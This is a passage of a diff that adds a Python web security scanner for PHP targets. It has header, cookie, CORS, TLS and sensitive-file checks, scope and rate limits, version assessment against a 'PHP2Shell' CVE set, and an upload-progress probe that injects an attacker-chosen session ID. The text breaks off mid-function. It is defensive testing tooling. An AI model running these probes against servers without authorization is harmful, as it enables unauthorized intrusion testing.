@@ -1,0 +1,2807 @@
+from __future__ import annotations
+
+import copy
+import ipaddress
+import json
+import os
+import re
+import secrets
+import socket
+import ssl
+import threading
+import time
+from contextlib import contextmanager
+from dataclasses import dataclass, field
+from datetime import datetime, timezone
+from functools import lru_cache
+from pathlib import Path
+from typing import Any
+from urllib.parse import quote, urljoin, urlsplit, urlunsplit
+
+import requests
+
+
+BASE_DIR = Path(__file__).resolve().parent
+DEFAULT_VULNERABILITIES_DIR = BASE_DIR / "vulnerabilities"
+
+REPORT_SCHEMA_VERSION = "2026.10"
+DEFAULT_ALLOWED_CIDRS = ("127.0.0.0/8", "::1/128")
+DEFAULT_ALLOWED_TARGET_PORTS = (80, 443, 8080, 8443)
+DEFAULT_MAX_REQUESTS_PER_SCAN = 120
+DEFAULT_SCAN_TIMEOUT_SECONDS = 120.0
+SCANNER_USER_AGENT = (
+    os.environ.get("VV_SCANNER_USER_AGENT", "").strip()
+    or "VulnCultScanner/2.0 (+https://vulncult.com/security)"
+)
+SEVERITY_ORDER = {"critical": 5, "high": 4, "medium": 3, "low": 2, "info": 1}
+STATUS_ORDER = {"fail": 5, "warn": 4, "confirmed": 3, "unknown": 2, "info": 1, "pass": 0}
+CONFIDENCE_BY_STATUS = {
+    "confirmed": "high",
+    "fail": "high",
+    "warn": "medium",
+    "pass": "high",
+    "unknown": "low",
+    "info": "low",
+}
+
+_REAL_GETADDRINFO = socket.getaddrinfo
+_DNS_STATE = threading.local()
+
+
+def _pinned_getaddrinfo(host, port, family=0, type=0, proto=0, flags=0):
+    state = getattr(_DNS_STATE, "pinned", None)
+    if state is not None:
+        keys, ips = state
+        host_text = host.decode("ascii", "ignore") if isinstance(host, bytes) else str(host)
+        if host_text.lower() in keys:
+            results = []
+            for ip in ips:
+                try:
+                    results.extend(_REAL_GETADDRINFO(ip, port, family, type, proto, flags))
+                except OSError:
+                    continue
+            if results:
+                return results
+            raise socket.gaierror(f"pinned target {host_text!r} has no usable address")
+    return _REAL_GETADDRINFO(host, port, family, type, proto, flags)
+
+
+socket.getaddrinfo = _pinned_getaddrinfo
+
+@lru_cache(maxsize=1)
+def load_vulnerability_catalog() -> dict[str, dict[str, Any]]:
+    configured = os.environ.get("VV_VULNERABILITIES_DIR", "").strip()
+    directory = Path(configured) if configured else DEFAULT_VULNERABILITIES_DIR
+    if not directory.is_dir():
+        raise RuntimeError(f"vulnerability catalog directory not found: {directory}")
+    catalog: dict[str, dict[str, Any]] = {}
+    for path in sorted(directory.glob("*.json")):
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except (OSError, json.JSONDecodeError) as exc:
+            raise RuntimeError(f"could not load vulnerability catalog {path}: {exc}") from exc
+        vuln_id = str(data.get("id") or "").strip()
+        if not vuln_id:
+            raise RuntimeError(f"vulnerability catalog {path} has no id")
+        catalog[vuln_id] = data
+    if not catalog:
+        raise RuntimeError(f"vulnerability catalog is empty: {directory}")
+    return catalog
+
+
+def vulnerability_spec(vuln_id: str) -> dict[str, Any]:
+    try:
+        return load_vulnerability_catalog()[vuln_id]
+    except KeyError as exc:
+        raise RuntimeError(f"vulnerability catalog has no entry for {vuln_id!r}") from exc
+
+
+def vulnerability_cve_ids(vuln_id: str) -> list[str]:
+    spec = vulnerability_spec(vuln_id)
+    return [str(entry["id"]) for entry in spec.get("cves", []) if entry.get("id")]
+
+
+def fixed_release_versions(vuln_id: str) -> list[str]:
+    spec = vulnerability_spec(vuln_id)
+    return [str(value) for value in spec.get("affected", {}).get("fixed_releases", [])]
+
+
+MODULE_CATALOG: list[dict[str, Any]] = [
+    {
+        "id": "headers",
+        "name": "Security headers",
+        "category": "Web",
+        "severity": "medium",
+        "description": "Audits CSP, HSTS, frame protection, MIME sniffing, referrer and permissions policies.",
+    },
+    {
+        "id": "cookies",
+        "name": "Cookie security",
+        "category": "Web",
+        "severity": "medium",
+        "description": "Flags session cookies missing Secure, HttpOnly or SameSite protections.",
+    },
+    {
+        "id": "cors",
+        "name": "CORS policy",
+        "category": "Web",
+        "severity": "high",
+        "description": "Detects reflected origins and wildcard policies that expose authenticated data.",
+    },
+    {
+        "id": "methods",
+        "name": "HTTP methods",
+        "category": "Web",
+        "severity": "low",
+        "description": "Reviews advertised methods and highlights risky options such as TRACE.",
+    },
+    {
+        "id": "disclosure",
+        "name": "Server disclosure",
+        "category": "Web",
+        "severity": "low",
+        "description": "Identifies banners and version headers that help attackers fingerprint the stack.",
+    },
+    {
+        "id": "listing",
+        "name": "Directory listing",
+        "category": "Web",
+        "severity": "medium",
+        "description": "Looks for exposed directory indexes that reveal files and application structure.",
+    },
+    {
+        "id": "tls",
+        "name": "TLS & transport",
+        "category": "Transport",
+        "severity": "high",
+        "description": "Confirms encrypted transport and evaluates HTTP Strict Transport Security.",
+    },
+    {
+        "id": "exposure",
+        "name": "Sensitive files",
+        "category": "Exposure",
+        "severity": "high",
+        "description": "Checks a short list of high-signal paths such as .git, .env and server status pages.",
+    },
+    {
+        "id": "php2shell",
+        "name": "PHP2Shell CVEs",
+        "category": "Runtime",
+        "severity": "critical",
+        "cves": vulnerability_cve_ids("php2shell"),
+        "fixed_versions": fixed_release_versions("php2shell"),
+        "description": "Assesses the published PHP2Shell CVE set across vulnerable PHP branches and deployment SAPIs.",
+    },
+]
+
+PROFILES: dict[str, list[str]] = {
+    "full": [module["id"] for module in MODULE_CATALOG],
+    "free": ["headers", "cookies"],
+    "web": ["headers", "cookies", "cors", "methods", "disclosure", "listing"],
+    "infrastructure": ["tls", "methods", "disclosure", "exposure"],
+    "php": ["php2shell"],
+}
+
+MODULE_CHECK_IDS: dict[str, list[str]] = {
+    "headers": ["security_headers"],
+    "cookies": ["cookies"],
+    "cors": ["cors"],
+    "methods": ["http_methods"],
+    "disclosure": ["server_disclosure"],
+    "listing": ["directory_listing"],
+    "tls": ["tls", "hsts", "tls_certificate", "tls_protocols"],
+    "exposure": ["exposed_files"],
+    "php2shell": [
+        "version",
+        "deployment",
+        "upload_progress",
+        "session_id_injection",
+        "session_exposure",
+        "active_probes",
+        "lab_chain_a",
+    ],
+}
+
+for _module in MODULE_CATALOG:
+    _module["checks"] = len(MODULE_CHECK_IDS.get(str(_module["id"]), []))
+
+CHECK_MODULES: dict[str, str] = {"scope": "core", "reachability": "core"}
+for _module_id, _check_ids in MODULE_CHECK_IDS.items():
+    for _check_id in _check_ids:
+        CHECK_MODULES[_check_id] = _module_id
+
+
+def modules_for_profile(profile: str) -> list[str]:
+    return list(PROFILES.get((profile or "full").strip().lower(), PROFILES["full"]))
+
+
+def module_name(module_id: str) -> str:
+    for module in MODULE_CATALOG:
+        if module["id"] == module_id:
+            return str(module["name"])
+    return "Core"
+
+
+class ScopeError(ValueError):
+    pass
+
+
+@dataclass
+class Target:
+    original: str
+    scheme: str
+    host: str
+    port: int
+    base_path: str
+    ips: list[str]
+    is_loopback: bool
+    base_url: str
+    verify_tls: bool
+    scope: str = "configured"
+    tls_verification_error: str = ""
+
+
+@dataclass
+class Check:
+    id: str
+    title: str
+    status: str
+    severity: str
+    summary: str
+    evidence: dict[str, Any] = field(default_factory=dict)
+    recommendation: str = ""
+    duration_ms: int = 0
+    module: str = ""
+    confidence: str = ""
+
+    def as_dict(self) -> dict[str, Any]:
+        return {
+            "id": self.id,
+            "title": self.title,
+            "status": self.status,
+            "severity": self.severity,
+            "summary": self.summary,
+            "evidence": self.evidence,
+            "recommendation": self.recommendation,
+            "duration_ms": self.duration_ms,
+            "module": self.module,
+            "module_name": module_name(self.module),
+            "confidence": self.confidence or CONFIDENCE_BY_STATUS.get(self.status, "low"),
+        }
+
+
+@contextmanager
+def pinned_dns(target: Target):
+    keys = {target.host.lower()}
+    try:
+        keys.add(target.host.encode("idna").decode("ascii").lower())
+    except UnicodeError:
+        pass
+    previous = getattr(_DNS_STATE, "pinned", None)
+    _DNS_STATE.pinned = (keys, tuple(target.ips))
+    try:
+        yield
+    finally:
+        if previous is None:
+            try:
+                del _DNS_STATE.pinned
+            except AttributeError:
+                pass
+        else:
+            _DNS_STATE.pinned = previous
+
+
+def _env_number(name: str, default: float, *, minimum: float = 0) -> float:
+    try:
+        value = float(os.environ.get(name, default))
+    except (TypeError, ValueError):
+        return default
+    return value if value >= minimum else default
+
+
+@dataclass
+class ScanBudget:
+    max_requests: int
+    timeout: float
+    started: float = field(default_factory=time.monotonic)
+    used: int = 0
+
+    @property
+    def deadline(self) -> float:
+        return self.started + self.timeout if self.timeout > 0 else float("inf")
+
+
+_BUDGET_STATE = threading.local()
+
+
+@contextmanager
+def scan_budget(
+    max_requests: int | None = None,
+    timeout: float | None = None,
+):
+    previous = getattr(_BUDGET_STATE, "current", None)
+    if previous is not None:
+        yield previous
+        return
+    budget = ScanBudget(
+        max_requests=(
+            max(1, int(_env_number("VV_MAX_REQUESTS_PER_SCAN", DEFAULT_MAX_REQUESTS_PER_SCAN)))
+            if max_requests is None
+            else max(1, int(max_requests))
+        ),
+        timeout=(
+            _env_number("VV_SCAN_TIMEOUT", DEFAULT_SCAN_TIMEOUT_SECONDS)
+            if timeout is None
+            else max(0.0, float(timeout))
+        ),
+    )
+    _BUDGET_STATE.current = budget
+    try:
+        yield budget
+    finally:
+        try:
+            del _BUDGET_STATE.current
+        except AttributeError:
+            pass
+
+
+def utc_now() -> str:
+    return datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+
+def allowed_target_ports() -> tuple[int, ...]:
+    raw = os.environ.get("VV_ALLOWED_TARGET_PORTS", "")
+    ports = []
+    for value in raw.split(","):
+        value = value.strip()
+        if not value:
+            continue
+        try:
+            port = int(value)
+        except ValueError:
+            continue
+        if 1 <= port <= 65535:
+            ports.append(port)
+    return tuple(ports) or DEFAULT_ALLOWED_TARGET_PORTS
+
+
+def allowed_networks(scope: str = "configured") -> list[ipaddress._BaseNetwork]:
+    if scope == "loopback":
+        values = list(DEFAULT_ALLOWED_CIDRS)
+    elif scope == "public":
+        values = ["0.0.0.0/0", "::/0"]
+    elif scope == "configured":
+        raw = os.environ.get("VV_ALLOWED_CIDRS", "")
+        values = [part.strip() for part in raw.split(",") if part.strip()] or list(DEFAULT_ALLOWED_CIDRS)
+    else:
+        raise ValueError("invalid target scope")
+    networks = []
+    for value in values:
+        try:
+            networks.append(ipaddress.ip_network(value, strict=False))
+        except ValueError:
+            continue
+    return networks
+
+
+def normalize_ip(value: str) -> ipaddress._BaseAddress:
+    address = ipaddress.ip_address(value)
+    if isinstance(address, ipaddress.IPv6Address) and address.ipv4_mapped:
+        return address.ipv4_mapped
+    return address
+
+
+def blocked_target_rules() -> tuple[list[str], list[ipaddress._BaseNetwork]]:
+    raw = os.environ.get("VV_BLOCKED_TARGETS", "")
+    hosts: list[str] = []
+    networks: list[ipaddress._BaseNetwork] = []
+    for value in raw.split(","):
+        value = value.strip().lower().rstrip(".")
+        if not value:
+            continue
+        candidate = value[2:] if value.startswith("*.") else value
+        try:
+            networks.append(ipaddress.ip_network(candidate, strict=False))
+            continue
+        except ValueError:
+            pass
+        hosts.append(candidate)
+    return hosts, networks
+
+
+def host_blocked(host: str, patterns: list[str]) -> bool:
+    lowered = (host or "").lower().rstrip(".")
+    return any(lowered == pattern or lowered.endswith(f".{pattern}") for pattern in patterns)
+
+
+def ip_allowed(
+    value: str,
+    networks: list[ipaddress._BaseNetwork],
+    *,
+    require_global: bool = False,
+) -> bool:
+    address = normalize_ip(value)
+    if require_global and not address.is_global:
+        return False
+    return any(address in network for network in networks)
+
+
+def validate_path(value: str, *, default: str = "/") -> str:
+    value = (value or default).strip()
+    if not value.startswith("/"):
+        value = "/" + value
+    if len(value) > 512 or "\r" in value or "\n" in value:
+        raise ValueError("invalid path")
+    return value
+
+
+def parse_target(raw: str, scope: str = "configured") -> Target:
+    raw = (raw or "").strip()
+    if not raw:
+        raise ScopeError("target URL is required")
+    if len(raw) > 2048:
+        raise ScopeError("target URL is too long")
+    parsed = urlsplit(raw)
+    if parsed.scheme.lower() not in ("http", "https"):
+        raise ScopeError("target must use http:// or https://")
+    if parsed.username or parsed.password:
+        raise ScopeError("target URLs with credentials are not allowed")
+    if not parsed.hostname:
+        raise ScopeError("target hostname is missing")
+    if parsed.query or parsed.fragment:
+        raise ScopeError("target must not include a query string or fragment")
+    scheme = parsed.scheme.lower()
+    host = parsed.hostname
+    blocked_hosts, blocked_networks = blocked_target_rules()
+    if host_blocked(host, blocked_hosts):
+        raise ScopeError("target is blocked by operator policy")
+    try:
+        port = parsed.port or (443 if scheme == "https" else 80)
+    except ValueError as exc:
+        raise ScopeError("invalid target port") from exc
+    if port < 1 or port > 65535:
+        raise ScopeError("invalid target port")
+
+    try:
+        infos = socket.getaddrinfo(host, port, type=socket.SOCK_STREAM)
+    except socket.gaierror as exc:
+        raise ScopeError(f"target hostname did not resolve: {exc}") from exc
+
+    ips = sorted({info[4][0] for info in infos})
+    if not ips:
+        raise ScopeError("target hostname did not resolve")
+    if any(
+        normalize_ip(ip) in network
+        for ip in ips
+        for network in blocked_networks
+    ):
+        raise ScopeError("target is blocked by operator policy")
+
+    networks = allowed_networks(scope)
+    require_global = scope == "public"
+    blocked = [ip for ip in ips if not ip_allowed(ip, networks, require_global=require_global)]
+    if blocked:
+        if require_global:
+            detail = "public scans only accept globally routable addresses"
+        else:
+            allowed = ", ".join(str(network) for network in networks)
+            detail = f"allowed: {allowed}"
+        raise ScopeError(
+            f"target resolves outside the configured scope (blocked: {', '.join(blocked)}; {detail})"
+        )
+
+    is_loopback = all(normalize_ip(ip).is_loopback for ip in ips)
+    if not is_loopback and port not in allowed_target_ports():
+        allowed_ports = ", ".join(str(value) for value in allowed_target_ports())
+        raise ScopeError(
+            f"target port {port} is not allowed for external targets (allowed: {allowed_ports})"
+        )
+    host_part = f"[{host}]" if ":" in host else host
+    base_path = parsed.path.rstrip("/")
+    base_url = urlunsplit((scheme, f"{host_part}:{port}", base_path, "", ""))
+    return Target(
+        original=raw,
+        scheme=scheme,
+        host=host,
+        port=port,
+        base_path=base_path,
+        ips=ips,
+        is_loopback=is_loopback,
+        base_url=base_url,
+        verify_tls=not is_loopback,
+        scope=scope,
+    )
+
+
+def request_once(
+    method: str,
+    url: str,
+    *,
+    headers: dict[str, str] | None = None,
+    data: bytes | str | None = None,
+    timeout: float = 8.0,
+    max_body: int = 262144,
+    verify_tls: bool = True,
+) -> dict[str, Any]:
+    started = time.monotonic()
+    session = requests.Session()
+    session.trust_env = False
+    request_headers = dict(headers or {})
+    request_headers.setdefault("Connection", "close")
+    request_headers.setdefault("User-Agent", SCANNER_USER_AGENT)
+    request_headers.setdefault("Accept", "*/*")
+    result: dict[str, Any] = {
+        "ok": False,
+        "url": url,
+        "method": method,
+        "status": None,
+        "headers": {},
+        "body": "",
+        "body_truncated": False,
+        "set_cookie": [],
+        "elapsed_ms": 0,
+        "error": None,
+    }
+    budget = getattr(_BUDGET_STATE, "current", None)
+    if budget is not None:
+        now = time.monotonic()
+        if budget.max_requests > 0 and budget.used >= budget.max_requests:
+            result["error"] = "scan request budget exhausted"
+            result["elapsed_ms"] = int((now - started) * 1000)
+            session.close()
+            return result
+        remaining = budget.deadline - now
+        if remaining <= 0:
+            result["error"] = "scan deadline exceeded"
+            result["elapsed_ms"] = int((now - started) * 1000)
+            session.close()
+            return result
+        timeout = min(timeout, max(0.1, remaining))
+        budget.used += 1
+    try:
+        response = session.request(
+            method,
+            url,
+            headers=request_headers,
+            data=data,
+            timeout=timeout,
+            allow_redirects=False,
+            stream=True,
+            verify=verify_tls,
+        )
+        raw = response.raw.read(max_body + 1, decode_content=True)
+        truncated = len(raw) > max_body
+        raw = raw[:max_body]
+        try:
+            set_cookie = response.raw.headers.getlist("Set-Cookie")
+        except AttributeError:
+            set_cookie = []
+        result.update(
+            {
+                "ok": True,
+                "status": response.status_code,
+                "headers": {key: value for key, value in response.headers.items()},
+                "body": raw.decode("utf-8", "replace"),
+                "body_truncated": truncated,
+                "set_cookie": set_cookie,
+                "elapsed_ms": int((time.monotonic() - started) * 1000),
+            }
+        )
+    except requests.exceptions.SSLError as exc:
+        result["error"] = f"TLS error: {exc}"
+    except requests.exceptions.Timeout:
+        result["error"] = "request timed out"
+    except requests.exceptions.ConnectionError as exc:
+        result["error"] = f"connection error: {exc}"
+    except requests.exceptions.RequestException as exc:
+        result["error"] = f"request error: {exc}"
+    finally:
+        result["elapsed_ms"] = result["elapsed_ms"] or int((time.monotonic() - started) * 1000)
+        session.close()
+    return result
+
+
+def multipart_body(
+    fields: list[tuple[str, str]],
+    files: list[tuple[str, str, bytes, str]],
+    boundary: str,
+) -> bytes:
+    chunks: list[bytes] = []
+    for name, value in fields:
+        chunks.append(
+            f'--{boundary}\r\nContent-Disposition: form-data; name="{name}"\r\n\r\n{value}\r\n'.encode()
+        )
+    for name, filename, content, content_type in files:
+        chunks.append(
+            (
+                f'--{boundary}\r\nContent-Disposition: form-data; name="{name}"; '
+                f'filename="{filename}"\r\nContent-Type: {content_type}\r\n\r\n'
+            ).encode()
+        )
+        chunks.append(content)
+        chunks.append(b"\r\n")
+    chunks.append(f"--{boundary}--\r\n".encode())
+    return b"".join(chunks)
+
+
+def extract_php_version(text: str) -> str | None:
+    patterns = (
+        r"PHP[/ ]?v?(\d+\.\d+\.\d+)",
+        r"PHP\s+Version\s+(\d+\.\d+\.\d+)",
+        r"php[_-]?version[\"']?\s*[:=]\s*[\"']?(\d+\.\d+\.\d+)",
+    )
+    for pattern in patterns:
+        match = re.search(pattern, text or "", re.IGNORECASE)
+        if match:
+            return match.group(1)
+    return None
+
+
+def parse_php_version(version: str | None) -> tuple[int, int, int] | None:
+    match = re.match(r"(\d+)\.(\d+)\.(\d+)", (version or "").strip())
+    if not match:
+        return None
+    return tuple(int(part) for part in match.groups())
+
+
+def _fixed_release_map(spec: dict[str, Any]) -> dict[tuple[int, int], tuple[int, int, int]]:
+    fixed: dict[tuple[int, int], tuple[int, int, int]] = {}
+    for release in spec.get("affected", {}).get("fixed_releases", []):
+        parsed = parse_php_version(str(release))
+        if parsed is not None:
+            fixed[(parsed[0], parsed[1])] = parsed
+    return fixed
+
+
+def version_text(value: tuple[int, int, int] | None) -> str | None:
+    return ".".join(str(part) for part in value) if value else None
+
+
+def assess_php_version(
+    version: str | None,
+    spec: dict[str, Any] | None = None,
+) -> dict[str, Any]:
+    spec = spec or vulnerability_spec("php2shell")
+    affected = spec.get("affected", {})
+    minimum = parse_php_version(str(affected.get("min_version", "")))
+    maximum = parse_php_version(str(affected.get("max_version", "")))
+    fixed_map = _fixed_release_map(spec)
+    range_text = f"{version_text(minimum) or 'unknown'} through {version_text(maximum) or 'unknown'}"
+
+    if not version:
+        return {
+            "status": "unknown",
+            "severity": "info",
+            "summary": "PHP version was not exposed by the target.",
+            "fixed_version": None,
+            "affected": None,
+            "branch": None,
+            "range": range_text,
+            "recommendation": "Confirm the runtime version from server inventory before treating the target as unaffected.",
+        }
+
+    parsed = parse_php_version(version)
+    if parsed is None:
+        return {
+            "status": "unknown",
+            "severity": "info",
+            "summary": f"Could not parse PHP version {version!r}.",
+            "fixed_version": None,
+            "affected": None,
+            "branch": None,
+            "range": range_text,
+            "recommendation": "Confirm the runtime version from server inventory.",
+        }
+
+    branch = (parsed[0], parsed[1])
+    branch_text = f"{branch[0]}.{branch[1]}"
+    fixed = fixed_map.get(branch)
+    fixed_text = version_text(fixed)
+    in_published_range = (
+        (minimum is None or parsed >= minimum) and (maximum is None or parsed <= maximum)
+    )
+
+    if fixed is not None and parsed >= fixed:
+        return {
+            "status": "pass",
+            "severity": "info",
+            "summary": f"PHP {version} is at or above the fixed {branch_text} release {fixed_text}.",
+            "fixed_version": fixed_text,
+            "affected": False,
+            "branch": branch_text,
+            "range": range_text,
+            "recommendation": (
+                str(
+                    spec.get("recommendations", {}).get(
+                        "fixed", "Keep PHP updated and restart every worker after upgrading."
+                    )
+                )
+                + " "
+                + str(spec.get("recommendations", {}).get("residual", ""))
+            ).strip(),
+        }
+    if fixed is not None:
+        return {
+            "status": "fail",
+            "severity": "critical",
+            "summary": f"PHP {version} is below the fixed {branch_text} release {fixed_text}.",
+            "fixed_version": fixed_text,
+            "affected": True,
+            "branch": branch_text,
+            "range": range_text,
+            "recommendation": (
+                f"Upgrade to PHP {fixed_text} or later and restart every worker. "
+                + str(spec.get("recommendations", {}).get("interim", ""))
+            ).strip(),
+        }
+    if in_published_range:
+        return {
+            "status": "fail",
+            "severity": "critical",
+            "summary": (
+                f"PHP {version} is inside the published affected range ({range_text}) "
+                f"and the {branch_text} branch has no official upstream fix."
+            ),
+            "fixed_version": None,
+            "affected": True,
+            "branch": branch_text,
+            "range": range_text,
+            "recommendation": (
+                "Upgrade to a supported PHP branch with a fixed release and restart every worker. "
+                + str(spec.get("recommendations", {}).get("interim", ""))
+            ).strip(),
+        }
+    return {
+        "status": "pass",
+        "severity": "info",
+        "summary": f"PHP {version} is outside the published affected range ({range_text}).",
+        "fixed_version": None,
+        "affected": False,
+        "branch": branch_text,
+        "range": range_text,
+        "recommendation": "Confirm the vendor advisory for this branch and keep PHP updated.",
+    }
+
+
+def infer_sapi(headers: dict[str, str], body: str, version: str | None) -> str:
+    lower_body = (body or "").lower()
+    server = (headers.get("Server") or "").lower()
+    powered = (headers.get("X-Powered-By") or "").lower()
+    if "sapi fpm-fcgi" in lower_body:
+        return "php-fpm (FPM)"
+    if "sapi apache2handler" in lower_body:
+        return "apache mod_php"
+    if "sapi cli-server" in lower_body:
+        return "php built-in server (lab)"
+    if "sapi cgi-fcgi" in lower_body:
+        return "php-cgi / FPM"
+    if "litespeed" in server:
+        return "litespeed"
+    if "apache" in server and version:
+        return "apache (SAPI unconfirmed)"
+    if "nginx" in server and version:
+        return "nginx + PHP (SAPI unconfirmed)"
+    if "php" in powered:
+        return "unknown PHP SAPI"
+    return "unknown"
+
+
+def _request_with_tls_fallback(
+    target: Target,
+    url: str,
+    *,
+    timeout: float = 8.0,
+) -> dict[str, Any]:
+    response = request_once("GET", url, timeout=timeout, verify_tls=target.verify_tls)
+    if (
+        not response["ok"]
+        and target.verify_tls
+        and str(response.get("error") or "").startswith("TLS error")
+    ):
+        target.tls_verification_error = str(response["error"])
+        target.verify_tls = False
+        response = request_once("GET", url, timeout=timeout, verify_tls=False)
+    return response
+
+
+def _upgrade_target_to_https(target: Target, destination: str, path: str) -> bool:
+    try:
+        parsed = urlsplit(destination)
+        port = parsed.port or 443
+    except ValueError:
+        return False
+    if parsed.scheme.lower() != "https" or not parsed.hostname:
+        return False
+    if parsed.username or parsed.password or parsed.query or parsed.fragment:
+        return False
+    if parsed.hostname.lower() != target.host.lower():
+        return False
+    expected_path = (target.base_path + path).rstrip("/") or "/"
+    actual_path = (parsed.path or "/").rstrip("/") or "/"
+    if actual_path != expected_path:
+        return False
+    if not target.is_loopback and port not in allowed_target_ports():
+        return False
+    host_part = f"[{target.host}]" if ":" in target.host else target.host
+    target.scheme = "https"
+    target.port = port
+    target.base_url = urlunsplit(("https", f"{host_part}:{port}", target.base_path, "", ""))
+    target.verify_tls = not target.is_loopback
+    target.tls_verification_error = ""
+    return True
+
+
+def check_reachability(target: Target, path: str) -> tuple[Check, dict[str, Any]]:
+    requested_url = target.base_url + path
+    url = requested_url
+    response = _request_with_tls_fallback(target, url)
+    if not response["ok"]:
+        return (
+            Check(
+                id="reachability",
+                title="Target reachability",
+                status="fail",
+                severity="info",
+                summary="The target did not respond to a plain GET request.",
+                evidence={
+                    "url": url,
+                    "error": response["error"],
+                    "tls_error": target.tls_verification_error,
+                    "duration_ms": response["elapsed_ms"],
+                },
+                recommendation="Confirm the URL, port, network route, and TLS configuration.",
+                duration_ms=response["elapsed_ms"],
+            ),
+            {},
+        )
+
+    upgraded = False
+    if target.scheme == "http":
+        destination = _https_redirect(
+            {
+                "status": response["status"],
+                "headers": response["headers"],
+                "url": url,
+            }
+        )
+        if destination and _upgrade_target_to_https(target, destination, path):
+            original = (
+                target.scheme,
+                target.port,
+                target.base_url,
+                target.verify_tls,
+                target.tls_verification_error,
+            )
+            upgraded_url = target.base_url + path
+            upgraded_response = _request_with_tls_fallback(target, upgraded_url)
+            if upgraded_response["ok"]:
+                url = upgraded_url
+                response = upgraded_response
+                upgraded = True
+            else:
+                (
+                    target.scheme,
+                    target.port,
+                    target.base_url,
+                    target.verify_tls,
+                    target.tls_verification_error,
+                ) = original
+
+    headers = response["headers"]
+    body = response["body"]
+    header_text = " ".join(f"{name}: {value}" for name, value in headers.items())
+    version = extract_php_version(header_text + " " + body)
+    sapi = infer_sapi(headers, body, version)
+    meta = {
+        "url": url,
+        "requested_url": requested_url,
+        "upgraded_to_https": upgraded,
+        "status": response["status"],
+        "server": headers.get("Server", ""),
+        "x_powered_by": headers.get("X-Powered-By", ""),
+        "content_type": headers.get("Content-Type", ""),
+        "headers": headers,
+        "set_cookie": response.get("set_cookie", []),
+        "php_version": version,
+        "sapi": sapi,
+        "body_snippet": body[:600],
+        "body_head": body[:4000],
+        "body_truncated": response["body_truncated"],
+        "tls_verification_error": target.tls_verification_error,
+    }
+    summary = f"Target responded with HTTP {response['status']} in {response['elapsed_ms']} ms."
+    if upgraded:
+        summary += " The plain HTTP endpoint was upgraded to its same-host HTTPS endpoint."
+    if target.tls_verification_error:
+        summary += " TLS certificate verification failed and is reported separately."
+    return (
+        Check(
+            id="reachability",
+            title="Target reachability",
+            status="pass",
+            severity="info",
+            summary=summary,
+            evidence={
+                "url": url,
+                "requested_url": requested_url,
+                "upgraded_to_https": upgraded,
+                "status": response["status"],
+                "server": meta["server"],
+                "x_powered_by": meta["x_powered_by"],
+                "tls_error": target.tls_verification_error,
+                "body_snippet": meta["body_snippet"],
+            },
+            duration_ms=response["elapsed_ms"],
+        ),
+        meta,
+    )
+
+
+def check_version(target: Target, meta: dict[str, Any]) -> Check:
+    version = meta.get("php_version")
+    spec = vulnerability_spec("php2shell")
+    cves = vulnerability_cve_ids("php2shell")
+    fixed_versions = fixed_release_versions("php2shell")
+    assessment = assess_php_version(version, spec)
+    return Check(
+        id="version",
+        title=f"{' / '.join(cves)} version exposure",
+        status=assessment["status"],
+        severity=assessment["severity"],
+        summary=assessment["summary"],
+        evidence={
+            "php_version": version,
+            "fixed_version": assessment["fixed_version"],
+            "fixed_versions": fixed_versions,
+            "affected_range": assessment["range"],
+            "affected": assessment["affected"],
+            "branch": assessment["branch"],
+            "cves": cves,
+            "source": "Server, X-Powered-By or response body",
+            "caveat": "Distribution vendors can backport fixes without changing the upstream version. Verify the vendor advisory and restart workers.",
+            "residual_risk": spec.get("recommendations", {}).get("residual"),
+        },
+        recommendation=assessment["recommendation"],
+        confidence="medium",
+    )
+
+
+def check_upload_progress(target: Target, probe_path: str) -> tuple[Check, dict[str, Any]]:
+    started = time.monotonic()
+    sid = "vv" + secrets.token_hex(12)
+    token = "vvprobe" + secrets.token_hex(8)
+    boundary = "vulncult" + secrets.token_hex(8)
+    body = multipart_body(
+        fields=[("PHP_SESSION_UPLOAD_PROGRESS", token), ("PHPSESSID", sid)],
+        files=[("vv_probe", "vv_probe.txt", b"VULNCULT_PROBE", "text/plain")],
+        boundary=boundary,
+    )
+    url = target.base_url + probe_path
+    response = request_once(
+        "POST",
+        url,
+        headers={
+            "Content-Type": f"multipart/form-data; boundary={boundary}",
+            "Cookie": f"PHPSESSID={sid}",
+        },
+        data=body,
+        timeout=10.0,
+        verify_tls=target.verify_tls,
+    )
+    duration = int((time.monotonic() - started) * 1000)
+    evidence: dict[str, Any] = {
+        "url": url,
+        "status": response["status"],
+        "error": response["error"],
+        "sid_reflected": sid in (response["body"] or ""),
+        "set_cookie": response["headers"].get("Set-Cookie", ""),
+        "body_snippet": (response["body"] or "")[:500],
+        "probe_boundary": boundary,
+    }
+    if not response["ok"]:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="unknown",
+            severity="info",
+            summary="The upload-progress probe could not be completed.",
+            evidence=evidence,
+            recommendation="Retry from a network position that can reach the target.",
+            duration_ms=duration,
+        )
+        return check, {"sid": sid, "accepted": False, "reflected": False}
+
+    body_lower = (response["body"] or "").lower()
+    status = response["status"] or 0
+    disabled = "upload progress" in body_lower and (
+        "disabled" in body_lower or "not enabled" in body_lower
+    )
+    blocked = status in (401, 403, 406, 429)
+    reflected = sid in (response["body"] or "") or sid in evidence["set_cookie"]
+    accepted = 0 < status < 500 and not blocked
+
+    if disabled:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="pass",
+            severity="info",
+            summary="The target indicates that session.upload_progress is disabled.",
+            evidence=evidence,
+            recommendation="Keep session.upload_progress disabled unless an application requires it.",
+            duration_ms=duration,
+        )
+    elif blocked:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="info",
+            severity="info",
+            summary=f"The probe was rejected with HTTP {status}; a WAF or auth layer may be present.",
+            evidence=evidence,
+            recommendation="Review the rejection reason and test only with authorization.",
+            duration_ms=duration,
+        )
+    elif status >= 500:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="unknown",
+            severity="info",
+            summary=f"The target returned HTTP {status} during the upload-progress probe.",
+            evidence=evidence,
+            recommendation="Inspect server logs; a 5xx response is not a vulnerability confirmation.",
+            duration_ms=duration,
+        )
+    elif reflected:
+        check = Check(
+            id="upload_progress",
+            title="session.upload_progress exposure",
+            status="warn",
+            severity="high",
+            summary=(
+                "The target accepted the upload-progress field and reflected the "
+                "attacker-controlled session ID. This is a session-state exposure indicator "
+                "for the configured PHP advisory set."
+            ),
+            evidence=evidence,
+            recommendation=(
+                "Upgrade PHP. As an interim control set session.upload_progress.enabled=Off, "
+                "session.use_only_cookies=On, and restart workers."
+            ),
+            duration_ms=duration,
+        )
